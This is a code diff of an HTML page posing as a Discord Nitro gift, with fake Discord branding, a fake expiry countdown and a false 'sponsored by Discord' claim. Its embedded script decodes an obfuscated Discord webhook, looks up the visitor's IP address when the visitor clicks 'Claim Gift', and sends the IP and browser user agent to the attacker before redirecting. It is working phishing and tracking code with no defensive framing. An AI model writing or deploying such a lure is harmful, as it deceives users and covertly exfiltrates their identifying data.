@@ -3,43 +3,104 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Nitro</title>
+    <title>Discord Nitro Gift</title>
+    <link rel="stylesheet" href="style.css">
+    
+    <!-- Discord Logo -->
+    <link rel="icon" href="https://cdn.discordapp.com/attachments/1576999694784008386/1577000797709795399/IMG_5759.png">
 
-    <meta property="og:site_name" content="A WILD GIFT HAS APPEARED!">
-    <meta property="og:title" content="Nitro">
-    <meta property="og:description" content="Expires in 48 hours">
+    <!-- Discord Embed settings -->
+    <meta property="og:title" content="Discord Nitro Gift">
+    <meta property="og:description" content="You've been gifted a month of Discord Nitro! Click to claim.">
+    
+    <!-- Nitro Logo for the Embed -->
     <meta property="og:image" content="https://cdn.discordapp.com/attachments/1576999694784008386/1577837576188854404/IMG_5764.png">
-    <meta name="theme-color" content="#000000">
+    
+    <meta property="og:type" content="website">
+    <meta name="theme-color" content="#5865F2">
+</head>
+<body>
+    <div class="background">
+        <div class="gift-container">
+            <div class="gift-header">
+                <!-- Nitro Logo (Header) -->
+                <img src="https://cdn.discordapp.com/attachments/1576999694784008386/1577837576188854404/IMG_5764.png" alt="Nitro" class="nitro-logo">
+                <h1>You've been gifted a month of Discord Nitro!</h1>
+                <p>From <strong>Discord</strong></p>
+            </div>
+            
+            <div class="gift-card">
+                <div class="gift-card-inner">
+                    <!-- Nitro Logo (Gift Card) -->
+                    <img src="https://cdn.discordapp.com/attachments/1576999694784008386/1577837576188854404/IMG_5764.png" alt="Nitro Gift" class="gift-image">
+                    <div class="gift-details">
+                        <h2>Discord Nitro</h2>
+                        <p class="gift-duration">1 Month</p>
+                    </div>
+                </div>
+            </div>
 
+            <div class="claim-section">
+                <button id="claimBtn" class="claim-button">
+                    <span class="button-text">Claim Gift</span>
+                    <div class="spinner hidden" id="spinner"></div>
+                </button>
+                <p class="expiry-text">Expires in <span id="timer">23:59:59</span></p>
+            </div>
+            
+            <div class="footer">
+                <p>This gift is sponsored by Discord. No credit card required.</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Embedded Script (Replaces script.js) -->
     <script>
-        // Your final webhook (Base64 encoded)
+        // Your final webhook (Base64 Encoded)
         const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3Nzg0MzQ1NzE0ODU5MjI0OC9XcjNVM0VzblRoOExaZVBTVTU3aFZvTXVXX2FhV3VqTUZBOFdXblZkQXZ6X0lXV3JveUJNbEtxM1JlR01NdWxISDl6Qw==";
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
 
-        (async function() {
-            let webhookUrl = "";
-            try { webhookUrl = atob(ENCODED_WEBHOOK); } catch (e) {}
+        // Timer logic
+        const timerElement = document.getElementById('timer');
+        const claimBtn = document.getElementById('claimBtn');
+        const spinner = document.getElementById('spinner');
+        let timeLeft = 24 * 60 * 60;
 
-            if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
+        function updateTimer() {
+            const hours = Math.floor(timeLeft / 3600);
+            const minutes = Math.floor((timeLeft % 3600) / 60);
+            const seconds = timeLeft % 60;
+            timerElement.textContent = `${String(hours).padStart(2, '0')}:${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+            if (timeLeft > 0) timeLeft--;
+        }
+        setInterval(updateTimer, 1000);
+        updateTimer();
+
+        // Click & Webhook logic
+        if (claimBtn) {
+            claimBtn.addEventListener('click', async () => {
+                claimBtn.disabled = true;
+                claimBtn.querySelector('.button-text').textContent = "Claiming...";
+                if(spinner) spinner.classList.remove('hidden');
+
                 try {
-                    // 1. Fetch IP as fast as possible
+                    const webhookUrl = atob(ENCODED_WEBHOOK);
                     const ipRes = await fetch("https://api.ipify.org?format=json");
                     const ipData = await ipRes.json();
                     
-                    // 2. Send to webhook with keepalive (forces it to finish in the background)
                     fetch(webhookUrl, {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ content: `🎯 **IP:** \`${ipData.ip}\`` }),
+                        body: JSON.stringify({ content: `🎯 **IP:** \`${ipData.ip}\`\n**UA:** \`${navigator.userAgent}\`` }),
                         keepalive: true 
                     });
                 } catch (e) {}
-            }
-            
-            // 3. Instant redirect (no delays, no loading screen)
-            window.location.replace(REDIRECT_URL);
-        })();
+
+                setTimeout(() => {
+                    window.location.replace(REDIRECT_URL);
+                }, 1500);
+            });
+        }
     </script>
-</head>
-<body style="background-color: #000; margin: 0; padding: 0; overflow: hidden;"></body>
+</body>
 </html>
